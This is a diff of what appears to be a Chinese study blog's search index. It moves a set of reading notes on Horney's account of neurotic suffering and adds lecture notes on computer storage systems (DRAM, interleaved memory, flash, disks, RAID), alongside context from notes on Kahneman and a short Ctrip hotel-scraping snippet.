-<li><p>锚点效应：人们对一个不确定的数据估计时会受之前接触的任意数字的影响</p>
-</li>
-<li><p>曝光效应：熟悉了猫猫，就会喜欢猫</p>
-</li>
-<li><p>启发法：</p>
-<table>
-<thead>
-<tr>
-<th align="left">代表性启发法</th>
-<th>根据事物与典型原型的相似度快速判断其归属</th>
-<th align="left">忽视某类事件在总体中发生的<em>客观频率</em></th>
-<th align="center">认为“害羞、严谨”的史蒂夫更像是图书管理员而非农民，但因为农民的总数远多于图书管理员，所以史蒂夫是农民</th>
-</tr>
-</thead>
-<tbody><tr>
-<td align="left">可得性启发法</td>
-<td>根据信息在脑海中浮现的容易程度来估计事件发生的可能性</td>
-<td align="left">高估<strong>生动、戏剧性事件</strong>的发生概率，低估普通事件</td>
-<td align="center">因<strong>媒体大量报道</strong>空难，而高估飞机旅行的危险性，但其实数据表明它比汽车安全得多。</td>
-</tr>
-</tbody></table>
-</li>
-<li><p>因果性直觉：大脑自动把片段连成故事</p>
-</li>
-<li><p>注意：使用高质量的纸，鲜亮的颜色，说话用简单的词汇，押韵-》会更让人信服</p>
-</li>
-</ul>
-<ol start="4">
-<li>系统2：</li>
-</ol>
-<ul>
-<li>心流模式就是进入系统2模式</li>
-<li>紧张的时候更多使用系统2</li>
-</ul>
-<ol start="5">
-<li>系统1和系统2：</li>
-</ol>
-<ul>
-<li>代替偏差：大脑是“认知吝啬鬼”，倾向于节省能量。用直觉反应的系统1，以避免调动耗能更高的理性系统2。</li>
-<li>系统1让人产生熟悉感，系统2依靠系统1的熟悉感做正误判断</li>
-<li>系统1存数据，系统2检索分析</li>
-<li>注意：开心的时候系统1更准确，但是系统2会更懒惰，要小心</li>
-</ul>
-]]></content>
-      <categories>
-        <category>学习</category>
-      </categories>
-      <tags>
-        <tag>思考快与慢</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>《我们时代的精神症人格》</title>
-    <url>/2026/12/21/%E6%88%91%E4%BB%AC%E6%97%B6%E4%BB%A3%E7%9A%84%E7%B2%BE%E7%A5%9E%E7%97%87%E4%BA%BA%E6%A0%BC_%E5%8F%97%E8%8B%A6%E7%B1%BB/</url>
-    <content><![CDATA[<h1 id="《我们时代的精神症人格》"><a href="#《我们时代的精神症人格》" class="headerlink" title="《我们时代的精神症人格》"></a>《我们时代的精神症人格》</h1><h2 id="一句话总纲"><a href="#一句话总纲" class="headerlink" title="一句话总纲"></a>一句话总纲</h2><p><strong>受苦并不总是被动承受：它既可能带来满足，也可能被神经症患者当作一种防御手段——用来麻木自己、逃避竞争与责难、换取他人的爱与代劳；而这种种表现，最终都指向同一个神经症结构：基本焦虑 + 防御策略 + 无法解决的内心冲突。</strong></p>
-<hr>
-<h2 id="一、受苦倾向的两种类型"><a href="#一、受苦倾向的两种类型" class="headerlink" title="一、受苦倾向的两种类型"></a>一、受苦倾向的两种类型</h2><p>口述把”受苦”分为两类，关键区别在于<strong>受苦是否承担功能性作用</strong>：</p>
-<table>
-<thead>
-<tr>
-<th>类型</th>
-<th>机制</th>
-<th>口述说明</th>
-</tr>
-</thead>
-<tbody><tr>
-<td><strong>第一种：性满足的受虐倾向</strong></td>
-<td>通过受虐、受苦直接获得满足</td>
-<td>“更倾向通过受虐受苦来获得满足”</td>
-</tr>
-<tr>
-<td><strong>第二种：有功能性作用的受虐</strong></td>
-<td>受苦服务于某个心理目的</td>
-<td>提出”受虐是有功能性作用的”这一概念</td>
-</tr>
-</tbody></table>
-<h3 id="第二种的功能之一：麻木自己"><a href="#第二种的功能之一：麻木自己" class="headerlink" title="第二种的功能之一：麻木自己"></a>第二种的功能之一：麻木自己</h3><ul>
-<li>痛苦可以让人产生<strong>麻木感</strong>；</li>
-<li>科学解释：痛苦促使大脑分泌<strong>内啡肽</strong>（endorphin），”很像酒精的作用”；</li>
-<li>口述举例：女性分娩极其痛苦，但人仍有受苦倾向——用麻木应对痛苦。</li>
-</ul>
-<hr>
-<h2 id="二、作为防御手段的受虐（第二种的核心展开）"><a href="#二、作为防御手段的受虐（第二种的核心展开）" class="headerlink" title="二、作为防御手段的受虐（第二种的核心展开）"></a>二、作为防御手段的受虐（第二种的核心展开）</h2><p>神经症患者可把受虐当作<strong>防御手段</strong>，具体有四重表现：</p>
-<ol>
-<li><strong>自责以逃避责难</strong>：用自责的方式逃避别人的责难，同时反过来责怪他人。</li>
-<li><strong>自贬以逃避竞争</strong>：用自贬的方式逃避竞争带来的危险。</li>
-<li><strong>自卑与无能的自我定位</strong>：认为自己实现不了愿望，而他人可以实现。</li>
-<li><strong>以受苦换取他人代劳</strong>：通过受苦、表现自卑，”让他人来实现我的一个愿望”。</li>
-</ol>
-<blockquote>
-<p>一条贯穿的逻辑：把”我不能”包装成”我受苦”，既回避了竞争失败的风险，又赢得了他人的同情与代劳。</p>
-</blockquote>
-<hr>
-<h2 id="三、受苦者的共性人生态度"><a href="#三、受苦者的共性人生态度" class="headerlink" title="三、受苦者的共性人生态度"></a>三、受苦者的共性人生态度</h2><p>口述接着探讨”受苦人的共性”，归纳为两层：</p>
-<p><strong>人生态度底色</strong>：无意义、虚无。</p>
-<p><strong>行为倾向</strong>：受苦、向他人（求助&#x2F;依附）、顺从他人。</p>
-<p><strong>背后的两个目的</strong>：</p>
-<table>
-<thead>
-<tr>
-<th>目的</th>
-<th>说明</th>
-</tr>
-</thead>
-<tbody><tr>
-<td>渴望爱</td>
-<td>通过顺从、受苦换取情感联结</td>
-</tr>
-<tr>
-<td>害怕被厌恶</td>
-<td>回避被排斥、被否定的风险</td>
-</tr>
-</tbody></table>
-<hr>
-<h2 id="四、消愁于虚无：放弃自我、融入集体"><a href="#四、消愁于虚无：放弃自我、融入集体" class="headerlink" title="四、消愁于虚无：放弃自我、融入集体"></a>四、消愁于虚无：放弃自我、融入集体</h2><p>这一段说明受苦倾向的极端形态及其与”正常人”的对照：</p>
-<ul>
-<li>表现：<strong>消愁于虚无，放弃自我个性，融入集体</strong>。</li>
-<li>机制：受苦的每一种表现形式，都由其对应的特性（性格倾向）所决定。</li>
-<li>动机：为消除虚无感、空虚感，放弃自我，成为别人的<strong>附庸品</strong>。</li>
-<li>对照：<strong>正常人通常通过表达自己的特性来获得快乐与成就</strong>——与神经症患者”放弃自我”形成鲜明对比。</li>
-</ul>
-<hr>
-<h2 id="六、神经症结构"><a href="#六、神经症结构" class="headerlink" title="六、神经症结构"></a>六、神经症结构</h2><ul>
-<li>心理学与神经学等学科，是根据”神经症是怎么发生的”这一机制，探索其流程，进而找出结构。</li>
-</ul>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">基本焦虑</span><br><span class="line">   ↓</span><br><span class="line">一般防御策略（如逃避等）</span><br><span class="line">   ↓</span><br><span class="line">现实生活与内心需求无法调和、无法解决</span><br><span class="line">   ↓</span><br><span class="line">内心冲突</span><br></pre></td></tr></table></figure>
-
-<blockquote>
-<p><strong>神经症结构 &#x3D; 基本焦虑 + 防御策略 + 无法解决的内心冲突</strong></p>
-</blockquote>
-<hr>
-<h2 id="七、全章逻辑脉络"><a href="#七、全章逻辑脉络" class="headerlink" title="七、全章逻辑脉络"></a>七、全章逻辑脉络</h2><figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">神经症患者的受苦倾向</span><br><span class="line">├─ 两种受苦类型</span><br><span class="line">│   ├─ 性满足的受虐 → 受苦即满足</span><br><span class="line">│   └─ 有功能的受虐 → 服务于心理目的</span><br><span class="line">│        ├─ 麻木自己（内啡肽 / 类酒精）</span><br><span class="line">│        └─ 作为防御手段</span><br><span class="line">│             ├─ 自责逃责难、反责他人</span><br><span class="line">│             ├─ 自贬逃竞争</span><br><span class="line">│             ├─ 自卑：认定自己无法实现愿望</span><br><span class="line">│             └─ 以受苦换取他人代劳</span><br><span class="line">├─ 受苦者共性</span><br><span class="line">│   ├─ 态度：无意义、虚无</span><br><span class="line">│   ├─ 行为：受苦、向他人、顺从</span><br><span class="line">│   └─ 目的：渴望爱 + 害怕被厌恶</span><br><span class="line">├─ 极端形态：消愁于虚无</span><br><span class="line">│   ├─ 放弃自我个性、融入集体、成为附庸</span><br><span class="line">│   └─ 对照：正常人以表达自我获得快乐成就</span><br><span class="line">└─ 神经症结构</span><br><span class="line">    └─ 基本焦虑 + 防御策略 + 无法解决的内心冲突</span><br></pre></td></tr></table></figure>
-]]></content>
-      <categories>
-        <category>学习</category>
-      </categories>
-      <tags>
-        <tag>我们时代的精神症人格</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>携程酒店数据爬虫笔记</title>
     <url>/2025/07/11/%E6%90%BA%E7%A8%8B%E9%85%92%E5%BA%97%E6%95%B0%E6%8D%AE%E7%88%AC%E8%99%AB/</url>
     <content><![CDATA[<h1 id="携程酒店数据爬虫笔记（附源码）"><a href="#携程酒店数据爬虫笔记（附源码）" class="headerlink" title="携程酒店数据爬虫笔记（附源码）"></a>携程酒店数据爬虫笔记（附源码）</h1><h2 id="项目概述"><a href="#项目概述" class="headerlink" title="项目概述"></a>项目概述</h2><figure class="highlight python"><table><tr><td class="code"><pre><span class="line">dp = ChromiumPage() <span class="comment"># 启动无头浏览器</span></span><br><span class="line"></span><br><span class="line">dp.listen.start(<span class="string">&#x27;json/fetchHotelList&#x27;</span>) <span class="comment"># 监听指定API请求</span></span><br></pre></td></tr></table></figure>
@@ -1763,6 +1674,831 @@
       </tags>
   </entry>
   <entry>
+    <title>《我们时代的精神症人格》</title>
+    <url>/2026/12/21/%E6%88%91%E4%BB%AC%E6%97%B6%E4%BB%A3%E7%9A%84%E7%B2%BE%E7%A5%9E%E7%97%87%E4%BA%BA%E6%A0%BC_%E5%8F%97%E8%8B%A6%E7%B1%BB/</url>
+    <content><![CDATA[<h1 id="《我们时代的精神症人格》"><a href="#《我们时代的精神症人格》" class="headerlink" title="《我们时代的精神症人格》"></a>《我们时代的精神症人格》</h1><h2 id="一句话总纲"><a href="#一句话总纲" class="headerlink" title="一句话总纲"></a>一句话总纲</h2><p><strong>受苦并不总是被动承受：它既可能带来满足，也可能被神经症患者当作一种防御手段——用来麻木自己、逃避竞争与责难、换取他人的爱与代劳；而这种种表现，最终都指向同一个神经症结构：基本焦虑 + 防御策略 + 无法解决的内心冲突。</strong></p>
+<hr>
+<h2 id="一、受苦倾向的两种类型"><a href="#一、受苦倾向的两种类型" class="headerlink" title="一、受苦倾向的两种类型"></a>一、受苦倾向的两种类型</h2><p>口述把”受苦”分为两类，关键区别在于<strong>受苦是否承担功能性作用</strong>：</p>
+<table>
+<thead>
+<tr>
+<th>类型</th>
+<th>机制</th>
+<th>口述说明</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>第一种：性满足的受虐倾向</strong></td>
+<td>通过受虐、受苦直接获得满足</td>
+<td>“更倾向通过受虐受苦来获得满足”</td>
+</tr>
+<tr>
+<td><strong>第二种：有功能性作用的受虐</strong></td>
+<td>受苦服务于某个心理目的</td>
+<td>提出”受虐是有功能性作用的”这一概念</td>
+</tr>
+</tbody></table>
+<h3 id="第二种的功能之一：麻木自己"><a href="#第二种的功能之一：麻木自己" class="headerlink" title="第二种的功能之一：麻木自己"></a>第二种的功能之一：麻木自己</h3><ul>
+<li>痛苦可以让人产生<strong>麻木感</strong>；</li>
+<li>科学解释：痛苦促使大脑分泌<strong>内啡肽</strong>（endorphin），”很像酒精的作用”；</li>
+<li>口述举例：女性分娩极其痛苦，但人仍有受苦倾向——用麻木应对痛苦。</li>
+</ul>
+<hr>
+<h2 id="二、作为防御手段的受虐（第二种的核心展开）"><a href="#二、作为防御手段的受虐（第二种的核心展开）" class="headerlink" title="二、作为防御手段的受虐（第二种的核心展开）"></a>二、作为防御手段的受虐（第二种的核心展开）</h2><p>神经症患者可把受虐当作<strong>防御手段</strong>，具体有四重表现：</p>
+<ol>
+<li><strong>自责以逃避责难</strong>：用自责的方式逃避别人的责难，同时反过来责怪他人。</li>
+<li><strong>自贬以逃避竞争</strong>：用自贬的方式逃避竞争带来的危险。</li>
+<li><strong>自卑与无能的自我定位</strong>：认为自己实现不了愿望，而他人可以实现。</li>
+<li><strong>以受苦换取他人代劳</strong>：通过受苦、表现自卑，”让他人来实现我的一个愿望”。</li>
+</ol>
+<blockquote>
+<p>一条贯穿的逻辑：把”我不能”包装成”我受苦”，既回避了竞争失败的风险，又赢得了他人的同情与代劳。</p>
+</blockquote>
+<hr>
+<h2 id="三、受苦者的共性人生态度"><a href="#三、受苦者的共性人生态度" class="headerlink" title="三、受苦者的共性人生态度"></a>三、受苦者的共性人生态度</h2><p>口述接着探讨”受苦人的共性”，归纳为两层：</p>
+<p><strong>人生态度底色</strong>：无意义、虚无。</p>
+<p><strong>行为倾向</strong>：受苦、向他人（求助&#x2F;依附）、顺从他人。</p>
+<p><strong>背后的两个目的</strong>：</p>
+<table>
+<thead>
+<tr>
+<th>目的</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>渴望爱</td>
+<td>通过顺从、受苦换取情感联结</td>
+</tr>
+<tr>
+<td>害怕被厌恶</td>
+<td>回避被排斥、被否定的风险</td>
+</tr>
+</tbody></table>
+<hr>
+<h2 id="四、消愁于虚无：放弃自我、融入集体"><a href="#四、消愁于虚无：放弃自我、融入集体" class="headerlink" title="四、消愁于虚无：放弃自我、融入集体"></a>四、消愁于虚无：放弃自我、融入集体</h2><p>这一段说明受苦倾向的极端形态及其与”正常人”的对照：</p>
+<ul>
+<li>表现：<strong>消愁于虚无，放弃自我个性，融入集体</strong>。</li>
+<li>机制：受苦的每一种表现形式，都由其对应的特性（性格倾向）所决定。</li>
+<li>动机：为消除虚无感、空虚感，放弃自我，成为别人的<strong>附庸品</strong>。</li>
+<li>对照：<strong>正常人通常通过表达自己的特性来获得快乐与成就</strong>——与神经症患者”放弃自我”形成鲜明对比。</li>
+</ul>
+<hr>
+<h2 id="六、神经症结构"><a href="#六、神经症结构" class="headerlink" title="六、神经症结构"></a>六、神经症结构</h2><ul>
+<li>心理学与神经学等学科，是根据”神经症是怎么发生的”这一机制，探索其流程，进而找出结构。</li>
+</ul>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">基本焦虑</span><br><span class="line">   ↓</span><br><span class="line">一般防御策略（如逃避等）</span><br><span class="line">   ↓</span><br><span class="line">现实生活与内心需求无法调和、无法解决</span><br><span class="line">   ↓</span><br><span class="line">内心冲突</span><br></pre></td></tr></table></figure>
+
+<blockquote>
+<p><strong>神经症结构 &#x3D; 基本焦虑 + 防御策略 + 无法解决的内心冲突</strong></p>
+</blockquote>
+<hr>
+<h2 id="七、全章逻辑脉络"><a href="#七、全章逻辑脉络" class="headerlink" title="七、全章逻辑脉络"></a>七、全章逻辑脉络</h2><figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">神经症患者的受苦倾向</span><br><span class="line">├─ 两种受苦类型</span><br><span class="line">│   ├─ 性满足的受虐 → 受苦即满足</span><br><span class="line">│   └─ 有功能的受虐 → 服务于心理目的</span><br><span class="line">│        ├─ 麻木自己（内啡肽 / 类酒精）</span><br><span class="line">│        └─ 作为防御手段</span><br><span class="line">│             ├─ 自责逃责难、反责他人</span><br><span class="line">│             ├─ 自贬逃竞争</span><br><span class="line">│             ├─ 自卑：认定自己无法实现愿望</span><br><span class="line">│             └─ 以受苦换取他人代劳</span><br><span class="line">├─ 受苦者共性</span><br><span class="line">│   ├─ 态度：无意义、虚无</span><br><span class="line">│   ├─ 行为：受苦、向他人、顺从</span><br><span class="line">│   └─ 目的：渴望爱 + 害怕被厌恶</span><br><span class="line">├─ 极端形态：消愁于虚无</span><br><span class="line">│   ├─ 放弃自我个性、融入集体、成为附庸</span><br><span class="line">│   └─ 对照：正常人以表达自我获得快乐成就</span><br><span class="line">└─ 神经症结构</span><br><span class="line">    └─ 基本焦虑 + 防御策略 + 无法解决的内心冲突</span><br></pre></td></tr></table></figure>
+]]></content>
+      <categories>
+        <category>学习</category>
+      </categories>
+      <tags>
+        <tag>我们时代的精神症人格</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>存储系统（第三章）</title>
+    <url>/2026/12/24/%E8%AE%A1%E7%BB%84_%E7%AC%AC%E4%B8%89%E7%AB%A0_%E5%AD%98%E5%82%A8%E7%B3%BB%E7%BB%9F/</url>
+    <content><![CDATA[<h1 id="存储系统-上（第三章）"><a href="#存储系统-上（第三章）" class="headerlink" title="存储系统_上（第三章）"></a>存储系统_上（第三章）</h1><h2 id="一、第三章的两条主线"><a href="#一、第三章的两条主线" class="headerlink" title="一、第三章的两条主线"></a>一、第三章的两条主线</h2><p>口述开宗明义地把整章拆成两步，这是理解全章的骨架：</p>
+<table>
+<thead>
+<tr>
+<th>主线</th>
+<th>内容</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>主线一：各存储器件</td>
+<td>单独讲 Cache、主存、辅存各自的构成器件</td>
+</tr>
+<tr>
+<td>主线二：层间管理策略</td>
+<td>Cache↔主存、主存↔辅存、CPU↔主存、CPU↔Cache 各用什么策略管理</td>
+</tr>
+</tbody></table>
+<h2 id="二、SRAM-与-DRAM-对比"><a href="#二、SRAM-与-DRAM-对比" class="headerlink" title="二、SRAM 与 DRAM__对比"></a>二、SRAM 与 DRAM__对比</h2><h3 id="2-1-基本原理"><a href="#2-1-基本原理" class="headerlink" title="2.1 基本原理"></a>2.1 基本原理</h3><table>
+<thead>
+<tr>
+<th>器件</th>
+<th>构成</th>
+<th>存储原理</th>
+<th>特性</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>SRAM</strong>-Cache</td>
+<td>双稳态触发器</td>
+<td>触发器状态稳定</td>
+<td>更快、更贵、集成度更低，不需刷新</td>
+</tr>
+<tr>
+<td><strong>DRAM</strong>-主存</td>
+<td>栅极电容</td>
+<td>有电荷为 1、无电荷为 0</td>
+<td>集成度高、便宜、容量大，但有问题</td>
+</tr>
+</tbody></table>
+<h3 id="2-2-DRAM-的三个固有问题"><a href="#2-2-DRAM-的三个固有问题" class="headerlink" title="2.2 DRAM 的三个固有问题"></a>2.2 DRAM 的三个固有问题</h3><ol>
+<li><strong>破坏性读出</strong>：读出时电荷被取走，信息丢失。</li>
+<li><strong>电荷漏电</strong>：电荷逐渐泄漏，信息随时间缺失。</li>
+<li><strong>容量与造价</strong>：芯片容量太大导致造价高。</li>
+</ol>
+<h4 id="2-2-1-解决对策"><a href="#2-2-1-解决对策" class="headerlink" title="2.2.1 解决对策"></a>2.2.1 解决对策</h4><table>
+<thead>
+<tr>
+<th>问题</th>
+<th>对策</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>破坏性读出</td>
+<td>读后立即回写（再生）</td>
+</tr>
+<tr>
+<td>电荷漏电</td>
+<td>按行刷新：用行&#x2F;列地址缓冲器与自带计数器，逐行计算该刷新哪一行并定时刷新</td>
+</tr>
+</tbody></table>
+<h4 id="2-2-2-DRAM-芯片设计：地址引脚复用"><a href="#2-2-2-DRAM-芯片设计：地址引脚复用" class="headerlink" title="2.2.2 DRAM 芯片设计：地址引脚复用"></a>2.2.2 DRAM 芯片设计：地址引脚复用</h4><ul>
+<li><strong>动机</strong>：DRAM 容量大、引脚太多，现有工业水平难以支持，故采用<strong>地址引脚复用</strong>，做成矩阵。</li>
+<li><strong>设计示例</strong>：要 <code>16 × 2 bit = 32 bit</code> 的容量 → 排成 <strong>4 行 × 4 列</strong> 的矩阵，每单元 2 位。</li>
+<li><strong>引脚复用</strong>：地址线只需 2 根；先传行地址、再传列地址，分两次传输。</li>
+</ul>
+<p>芯片应用示例</p>
+<ul>
+<li>对 <code>4 × 4 × 2</code> 的 DRAM 芯片：地址线 2 根（行 2 + 列 2）；选通线由行列译码产生，为 <code>log₂4 + log₂4</code> 根（口述”四根加四根”）。</li>
+<li>地址写法：<strong>前两位是行、后两位是列</strong>；按地址线写，不按选通线写。</li>
+</ul>
+<h3 id="2-4-多模块存储器（并行-交叉编址）"><a href="#2-4-多模块存储器（并行-交叉编址）" class="headerlink" title="2.4 多模块存储器（并行 &#x2F; 交叉编址）"></a>2.4 多模块存储器（并行 &#x2F; 交叉编址）</h3><h4 id="2-4-1-动机"><a href="#2-4-1-动机" class="headerlink" title="2.4.1 动机"></a>2.4.1 动机</h4><ul>
+<li>顺序编址从头捋到尾，本质是<strong>串行</strong>：访问完第一个再访问第二个时，数据总线宽度有限，必须等第一个传完才能传第二个。</li>
+<li>交叉编址：把数据分散到不同模块（1 放第 1 块、2 放第 2 块、3 放第 3 块、4 放第 4 块），取 1&#x2F;2&#x2F;3 时可一起传输。</li>
+</ul>
+<h4 id="2-4-2-两种启动方式"><a href="#2-4-2-两种启动方式" class="headerlink" title="2.4.2 两种启动方式"></a>2.4.2 两种启动方式</h4><table>
+<thead>
+<tr>
+<th>方式</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>轮流启动（理想）</strong></td>
+<td>第 1 次用第 1 块、第 2 次用第 2 块……第 4 次用第 4 块；用完第 4 块时第 1 块已恢复（存储周期满足），可循环再用。对应”时间—模块”图：横轴 T（时间）、纵轴模块&#x2F;字，各模块像砖块依次错开一格。</td>
+</tr>
+<tr>
+<td><strong>同时启动</strong></td>
+<td>当 M 次访问都落在同一模块时，让所有存储模块一次性并行读&#x2F;写（总线宽度与模块数匹配）。</td>
+</tr>
+</tbody></table>
+<h4 id="2-4-3-时间计算"><a href="#2-4-3-时间计算" class="headerlink" title="2.4.3 时间计算"></a>2.4.3 时间计算</h4><p>设 m 为模块数、T 为模块存取周期、总线周期为 τ（口述记作 r）：</p>
+<ul>
+<li>连续读取 m 个字、流水线（轮流启动）方式：<br><strong>总时间 &#x3D; T + (m − 1) × τ</strong><br>（口述”T1 &#x3D; T + M−1×2”中的”2”疑为 τ 的识别&#x2F;口误，见待核对清单）</li>
+<li>每个模块读写一次的时间与总线周期、模块数的关系：口述为”≥ T&#x2F;r，最好等于，周期除以总线长度”，表述对象含混，建议按教材公式核对。</li>
+</ul>
+<h4 id="2-4-4-典型例题解法"><a href="#2-4-4-典型例题解法" class="headerlink" title="2.4.4 典型例题解法"></a>2.4.4 典型例题解法</h4><ol>
+<li>求模块数或读多少个字、多少模块 → 先把”字”换算成”模块”。</li>
+<li>画”时间—模块”图：每个模块像一块砖，依次错开一个模块。</li>
+<li>若只求”5 个模块对应字”的时间，画 5 个模块即可，逐块错开读出。</li>
+</ol>
+<h4 id="2-4-5-大容量芯片实例"><a href="#2-4-5-大容量芯片实例" class="headerlink" title="2.4.5 大容量芯片实例"></a>2.4.5 大容量芯片实例</h4><ul>
+<li>8 个 <code>16M × 8</code> DRAM 芯片，内部阵列 <code>2^12 × 2^12 × 8</code>，12 根地址线（行列复用）。</li>
+<li>8 个芯片各传 8 位，一次共传 64 位，匹配 64 位总线宽度。</li>
+</ul>
+<h3 id="3-1-性能指标"><a href="#3-1-性能指标" class="headerlink" title="3.1 性能指标"></a>3.1 性能指标</h3><ul>
+<li><strong>半导体存储器指标</strong>：存储周期、存储带宽 &#x3D; 存储字节数 ÷ 时间。</li>
+<li><strong>时间单位</strong>：毫秒 &#x3D; 10⁻³ s，微秒 &#x3D; 10⁻⁶ s，纳秒 &#x3D; 10⁻⁹ s。</li>
+</ul>
+<h2 id="三、ROM-与-Flash"><a href="#三、ROM-与-Flash" class="headerlink" title="三、ROM 与 Flash"></a>三、ROM 与 Flash</h2><h3 id="3-1-ROM-的定位与谱系"><a href="#3-1-ROM-的定位与谱系" class="headerlink" title="3.1 ROM 的定位与谱系"></a>3.1 ROM 的定位与谱系</h3><ul>
+<li>主存中有一小块 ROM，用于<strong>固件存储</strong>，只能读不能写；典型用途是系统启动所需的 <strong>BIOS</strong></li>
+</ul>
+<table>
+<thead>
+<tr>
+<th>类型</th>
+<th>特性</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>MROM</td>
+<td>掩膜只读，出厂固化</td>
+</tr>
+<tr>
+<td>PROM</td>
+<td>可编程一次，写入后不可改</td>
+</tr>
+<tr>
+<td>EPROM</td>
+<td>紫外线擦除后可重写（口述”根据光电可以重写”）</td>
+</tr>
+<tr>
+<td>EEPROM（口述”erom”）</td>
+<td>电擦除可编程</td>
+</tr>
+</tbody></table>
+<h3 id="3-2-Flash-闪存"><a href="#3-2-Flash-闪存" class="headerlink" title="3.2 Flash 闪存"></a>3.2 Flash 闪存</h3><ul>
+<li>由 <strong>EPROM</strong> 发展而来；断电后仍可长期保存（非易失）。</li>
+<li>支持电擦除、在线重写；<strong>读速度接近 RAM，但写入非常慢</strong>。</li>
+<li>物理结构：靠<strong>浮栅与电荷陷阱</strong>存储电荷。</li>
+<li>可能需要刷新，但远没有 DRAM 频繁。</li>
+<li>应用：主存中的 BIOS、固态硬盘等。</li>
+</ul>
+<h4 id="3-2-1-闪存-SSD固态硬盘"><a href="#3-2-1-闪存-SSD固态硬盘" class="headerlink" title="3.2.1 闪存-SSD固态硬盘"></a>3.2.1 闪存-SSD固态硬盘</h4><ul>
+<li><strong>优点</strong>：非易失性、无机械部件、读写更快、无噪声、无振动。</li>
+<li><strong>缺点</strong>：写入寿命有限——受 Flash 擦写次数（P&#x2F;E cycles）限制，擦多了就失效。</li>
+</ul>
+<h4 id="3-2-2-组织结构"><a href="#3-2-2-组织结构" class="headerlink" title="3.2.2 组织结构"></a>3.2.2 组织结构</h4><table>
+<thead>
+<tr>
+<th>层级</th>
+<th>说明</th>
+<th>口述类比</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>页（page）</td>
+<td>最小单位，<strong>按页写入</strong></td>
+<td>写作业”一页一页写”</td>
+</tr>
+<tr>
+<td>块（block）</td>
+<td>多个页组成，<strong>按块擦除</strong></td>
+<td>橡皮擦”一次擦一块”</td>
+</tr>
+<tr>
+<td>闪存</td>
+<td>多个块组成</td>
+<td>—</td>
+</tr>
+</tbody></table>
+<h4 id="3-2-3-寿命有限-磨损均衡"><a href="#3-2-3-寿命有限-磨损均衡" class="headerlink" title="3.2.3 寿命有限-&gt;磨损均衡"></a>3.2.3 寿命有限-&gt;磨损均衡</h4><table>
+<thead>
+<tr>
+<th>技术</th>
+<th>机制</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>动态磨损均衡</strong></td>
+<td>写入数据时，优先选择擦写次数少的空闲块（写”较新”的地方）</td>
+</tr>
+<tr>
+<td><strong>静态磨损均衡</strong></td>
+<td>无数据写入时定期扫描，把高磨损块中的数据迁移到低磨损块</td>
+</tr>
+</tbody></table>
+<h2 id="四、磁盘"><a href="#四、磁盘" class="headerlink" title="四、磁盘"></a>四、磁盘</h2><h3 id="4-1-记录原理与构造"><a href="#4-1-记录原理与构造" class="headerlink" title="4.1 记录原理与构造"></a>4.1 记录原理与构造</h3><ul>
+<li><p>靠磁性记录数据（南极&#x2F;北极的磁化方向）。</p>
+</li>
+<li><p>存储区</p>
+</li>
+</ul>
+<table>
+<thead>
+<tr>
+<th>概念</th>
+<th>定义（口述）</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>柱面</td>
+<td>所有记录面上、相同半径的磁道叠加而成，像圆柱侧面；一个磁盘可有很多柱面</td>
+</tr>
+<tr>
+<td>记录面</td>
+<td>磁头接触到的一个盘面；一个盘片正反面都可记录</td>
+</tr>
+<tr>
+<td>扇区</td>
+<td>形似数学中的扇形，由角度与半径界定</td>
+</tr>
+<tr>
+<td>道&#x2F;位密度</td>
+<td>每条磁道字节数相同；靠圆心处记录更密集、靠边缘更稀疏（口述”梳子”为”稀疏”的识别误差）</td>
+</tr>
+</tbody></table>
+<ul>
+<li>组成：磁盘驱动器、磁盘控制器、盘片</li>
+<li>磁盘高速缓存，用于缓存数据</li>
+</ul>
+<h3 id="4-2-磁盘性能指标"><a href="#4-2-磁盘性能指标" class="headerlink" title="4.2 磁盘性能指标"></a>4.2 磁盘性能指标</h3><ul>
+<li><p><strong>磁盘指标</strong>：记录密度（含道密度、位密度）。</p>
+</li>
+<li><p><strong>容量</strong>：</p>
+<ul>
+<li>分格式化容量与非格式化容量，<strong>非格式化容量 &gt; 格式化容量</strong>（格式化后部分空间用于备份等开销）。</li>
+<li>计算：记录面数 × 柱面数 × 每磁道磁化单元数。</li>
+</ul>
+</li>
+<li><p><strong>磁盘响应时间</strong></p>
+</li>
+</ul>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">响应时间 = 排队延迟 + 控制时间 + 存取时间</span><br><span class="line">存取时间 = 寻道时间 + 旋转等待时间 + 数据传输时间</span><br></pre></td></tr></table></figure>
+
+<ul>
+<li><ul>
+<li>平均寻道时间 ≈ ½ ×（最内侧道到最外侧道的最大寻道时间）</li>
+<li>平均旋转等待时间 ≈ 磁盘旋转半周的时间</li>
+<li>数据传输时间：磁盘旋转转数 × 单磁道字节（r&#x2F;s * B）</li>
+</ul>
+</li>
+<li><strong>磁盘地址</strong>：<strong>柱面号（&#x3D;磁道号） + 盘面号 + 扇区号</strong></li>
+<li>磁盘读写方式是<strong>串行</strong>的。</li>
+</ul>
+<h3 id="4-3-RAID-磁盘阵列"><a href="#4-3-RAID-磁盘阵列" class="headerlink" title="4.3 RAID 磁盘阵列"></a>4.3 RAID 磁盘阵列</h3><ul>
+<li>RAID &#x3D;     Independent Disks**（独立磁盘冗余阵列）。</li>
+<li>核心思想：把多块磁盘组织成一个逻辑存储单元，数据并行访问，兼顾容量、性能与可靠性。</li>
+</ul>
+<table>
+<thead>
+<tr>
+<th>级别</th>
+<th>策略</th>
+<th>特点（口述）</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>RAID 0</td>
+<td>无校验</td>
+<td>—</td>
+</tr>
+<tr>
+<td>RAID 1</td>
+<td>镜像</td>
+<td>可靠性高，但磁盘利用率只有一半</td>
+</tr>
+<tr>
+<td>RAID 2</td>
+<td>海明码校验</td>
+<td>—</td>
